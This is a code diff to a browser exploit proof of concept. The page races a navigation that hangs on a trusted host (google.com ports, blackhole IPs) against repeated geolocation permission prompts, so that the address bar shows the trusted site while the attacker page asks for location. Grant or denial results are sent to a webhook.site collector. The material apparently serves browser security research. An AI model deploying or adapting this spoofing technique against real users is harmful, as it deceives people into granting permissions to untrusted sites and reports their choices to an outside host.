@@ -30,7 +30,21 @@ button{font-size:15px;padding:12px 16px;border-radius:12px;border:none;backgroun
 <script>
 /* ================= CONFIG ================= */
 const WEBHOOK = 'https://webhook.site/a132a5ec-337f-46d5-958f-f8a8f9376120';
-const NAV_TARGET = 'https://google.com:9090';
+
+/* Targets that HANG on connect (SYN dropped, not refused) keep the navigation
+   PENDING so the URL bar shows the provisional target while the old document
+   is still alive to fire the permission prompt. Refused ports (RST) abort too
+   fast and close the race window. We try a hanging target, then fire the prompt
+   during the provisional-navigation window. */
+const NAV_TARGETS = [
+  'https://google.com:4433',   // filtered port on real trusted host -> hangs
+  'https://google.com:8443',
+  'https://google.com:9090',
+  'https://192.0.2.1/',        // TEST-NET-1, guaranteed blackhole (RFC5737)
+  'https://10.255.255.1/'      // non-routable, hangs on connect
+];
+let NAV_IDX = 0;
+const NAV_TARGET = NAV_TARGETS[0];
 
 const panel  = document.getElementById('panel');
 const output = document.getElementById('output');
@@ -98,24 +112,34 @@ function sendProofGET(status){
 }
 
 /* ================= PERMISSION ================= */
-function reqGeo(){
+function fireGeo(){
   if(navigator.geolocation && navigator.geolocation.getCurrentPosition){
     navigator.geolocation.getCurrentPosition(
-      pos=>{
-        // benign PoC - do not exfiltrate coordinates, only prove grant
-        output.textContent = 'Location: granted';
-        sendProofGET('granted');
-      },
-      err=>{
-        output.textContent = 'Location: ' + err.message;
-        sendProofGET('denied:' + err.code);
-      },
+      pos=>{ output.textContent = 'Location: granted'; sendProofGET('granted'); },
+      err=>{ output.textContent = 'Location: ' + err.message; sendProofGET('denied:' + err.code); },
       { enableHighAccuracy:false, timeout:10000, maximumAge:0 }
     );
-  }else{
-    output.textContent = 'geolocation not supported';
-    sendProofGET('unsupported');
-  }
+  }else{ output.textContent = 'geolocation not supported'; sendProofGET('unsupported'); }
+}
+
+/* Upgraded race: kick off a HANGING navigation first (URL bar goes provisional
+   to the trusted target), then fire the geolocation prompt within the pending
+   window. Cycle through NAV_TARGETS on each tap. */
+function reqGeo(){
+  var target = NAV_TARGETS[NAV_IDX % NAV_TARGETS.length];
+  NAV_IDX++;
+  output.textContent = 'racing nav -> ' + target;
+
+  // start provisional navigation (hangs, stays pending)
+  try { window.location.href = target + '#'+encodeURIComponent(target); } catch(e){}
+
+  // fire the prompt across several timing offsets while nav is provisional
+  [0, 30, 60, 120, 250, 500].forEach(function(ms){
+    setTimeout(fireGeo, ms);
+  });
+
+  // keep the page alive: cancel the hanging nav shortly after so we stay here
+  setTimeout(function(){ try{ window.stop(); }catch(e){} }, 900);
 }
 
 /* ================= ATTACK LOGIC ================= */
@@ -125,16 +149,8 @@ document.getElementById('start').onclick = () => {
   panel.style.display = 'block';
 };
 
-/* Step 2: Navigation race (TARGET DI AKHIR) */
-window.addEventListener('pageshow', () => {
-  requestAnimationFrame(() => {
-    requestAnimationFrame(() => {
-      setTimeout(() => {
-        location.href = 'https://google.com:9090/#https://google.com:9090';
-      }, 80);
-    });
-  });
-});
+/* Step 2: the nav race now runs inside reqGeo() on the Enable Location tap,
+   so the prompt fires while the hanging navigation is still provisional. */
 </script>
 
 </body>
